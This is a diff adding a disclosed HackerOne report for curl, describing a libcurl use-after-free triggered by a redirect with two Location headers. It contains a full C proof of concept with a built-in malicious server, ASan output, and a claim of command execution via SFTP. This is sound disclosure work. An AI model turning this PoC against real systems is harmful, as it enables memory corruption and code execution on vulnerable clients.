@@ -1,0 +1,121 @@
+{
+  "id": 4237284,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC80MjM3Mjg0",
+  "url": "https://hackerone.com/reports/4237284",
+  "title": "CVE-2026-125702: failed redirect another protocol upload UAF",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "medium",
+  "readable_substate": "Resolved",
+  "created_at": "2026-11-25T07:42:09.553Z",
+  "submitted_at": "2026-11-25T07:42:09.906Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "wakefield",
+    "url": "/wakefield",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/cr8swkcgs5on6o1d6hvjnw2sjhdc/bcd838120b083f3e4634394be4e842b070658eb8ca2ee90ff88b1e7555d99fdf"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 35663,
+    "url": "https://hackerone.com/curl",
+    "handle": "curl",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/000/035/663/2faf4c279d437d64bfda6d23d62ce1833813a4d9_original.png/bcd838120b083f3e4634394be4e842b070658eb8ca2ee90ff88b1e7555d99fdf",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/000/035/663/2faf4c279d437d64bfda6d23d62ce1833813a4d9_original.png/3c93eb467513f5b14156ff4fede2c4636f707fb236b4ad7f308d529c1dd0b660"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": false,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "curl",
+      "twitter_handle": "",
+      "website": "https://curl.se",
+      "about": "cURL is an Open Source project providing a library and command-line tool doing internet transfers"
+    }
+  },
+  "has_bounty?": false,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": false,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [
+    "CVE-2026-125702"
+  ],
+  "singular_disclosure_disabled": true,
+  "disclosed_at": "2026-11-30T16:09:48.730Z",
+  "bug_reporter_agreed_on_going_public_at": null,
+  "team_member_agreed_on_going_public_at": "2026-11-30T14:40:54.651Z",
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary:\nWhen a malicious HTTP server answers a CURLOPT_HTTPPOST upload with one 307 that has two Location headers, libcurl 8.16.0 to 8.23.0 keeps the form reader on the easy handle, and the next upload on that handle reads the form part that libcurl freed when the application cleared CURLOPT_HTTPPOST and calls the readfunc pointer stored in it. Master changed this in acf8a65be7 (#23505) as a plain bug fix, and no release has it yet. The application only uses documented calls in their normal order: a form POST, CURLOPT_HTTPPOST set to NULL, then an upload on the same handle.\n\n## Affected version\nThe PoC below holds both the malicious server and the client and uploads to file:// so no SSH server is needed, and against ASan builds it reported the use after free in 5 of 10 runs on 8.23.0, 5 of 10 on 8.22.0 and 0 of 10 on master.\n\n## Steps To Reproduce:\nBuild it with `cc -fsanitize=address poc.c -lcurl` against an ASan libcurl and run `./poc` a few times.\n\n```c\n#include <curl/curl.h>\n#include <arpa/inet.h>\n#include <stdio.h>\n#include <string.h>\n#include <unistd.h>\nstatic char form[1 << 20];\nstatic size_t rd(char *p, size_t s, size_t n, void *u) { static int done; return done++ ? 0 : (memcpy(p, \"new\\n\", 4), 4); }\nint main(void) {\n  struct sockaddr_in a = { AF_INET, htons(23601), { htonl(INADDR_LOOPBACK) } };\n  int l = socket(AF_INET, SOCK_STREAM, 0), one = 1;\n  int rb = 2304; setsockopt(l, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one)); setsockopt(l, SOL_SOCKET, SO_RCVBUF, &rb, sizeof(rb)); bind(l, (void *)&a, sizeof(a)); listen(l, 1);\n  if(!fork()) { /* malicious HTTP server: read part of the POST body, answer one 307 with two Location headers */\n    char buf[65536]; size_t got = 0; ssize_t n; int c = accept(l, NULL, NULL);\n    while(got < 70000 && (n = read(c, buf, sizeof(buf))) > 0) got += n;\n    dprintf(c, \"HTTP/1.1 307 T\\r\\nLocation: /a\\r\\nLocation: /b\\r\\nContent-Length: 0\\r\\n\\r\\n\"); sleep(2); _exit(0); }\n  struct curl_httppost *post = NULL, *last = NULL;\n  CURL *e = curl_easy_init();\n  memset(form, 'P', sizeof(form));\n  curl_formadd(&post, &last, CURLFORM_COPYNAME, \"f\", CURLFORM_PTRCONTENTS, form, CURLFORM_CONTENTSLENGTH, (long)sizeof(form), CURLFORM_END);\n  curl_easy_setopt(e, CURLOPT_URL, \"http://127.0.0.1:23601/\");\n  curl_easy_setopt(e, CURLOPT_HTTPPOST, post);\n  curl_easy_setopt(e, CURLOPT_FOLLOWLOCATION, 1L);\n  printf(\"post: %d\\n\", (int)curl_easy_perform(e));\n  curl_easy_setopt(e, CURLOPT_HTTPPOST, NULL); /* done with the form: libcurl frees its copy of the form part */\n  curl_formfree(post);\n  curl_easy_setopt(e, CURLOPT_URL, \"file:///tmp/poc-upload\");\n  curl_easy_setopt(e, CURLOPT_UPLOAD, 1L);\n  curl_easy_setopt(e, CURLOPT_READFUNCTION, rd);\n  printf(\"upload: %d\\n\", (int)curl_easy_perform(e));\n  return 0; }\n```\n\nOutput on 8.23.0 (ASan):\n\n```\nERROR: AddressSanitizer: heap-use-after-free, READ of size 8\n    #0 readback_part lib/mime.c:835\n    #1 Curl_mime_read lib/mime.c:1572\n    #3 Curl_client_read lib/sendf.c:1240\n    #4 file_upload lib/file.c:369\nfreed by thread T0 here:\n    #1 setopt_pointers lib/setopt.c:1456\n    #4 main poc.c:24\n```\n\n## Impact\n\n## Summary:\nIf the upload goes to an SFTP server that sends one SSH_MSG_IGNORE before its HANDLE reply, that server fills the freed memory and picks the call target, and an unmodified pycurl script on stock Ubuntu 26.04 ran a command chosen by the two servers in 30 of 30 runs with ASLR on (20 of 20 with the pip pycurl 7.49.0 wheel, which bundles libcurl 8.23.0).",
+  "weakness": {
+    "id": 50,
+    "name": "Use After Free"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [],
+  "allow_singular_disclosure_at": null,
+  "vote_count": 6,
+  "voters": [
+    "2026",
+    "rh2-1",
+    "1rhino2",
+    "juan4200",
+    "falcon17cgg",
+    "kernel_panic_and_bake_at_350"
+  ],
+  "severity": {
+    "rating": "medium",
+    "author_type": "Team"
+  },
+  "structured_scope": {
+    "databaseId": 18844,
+    "asset_type": "SOURCE_CODE",
+    "asset_identifier": "https://github.com/curl/curl",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
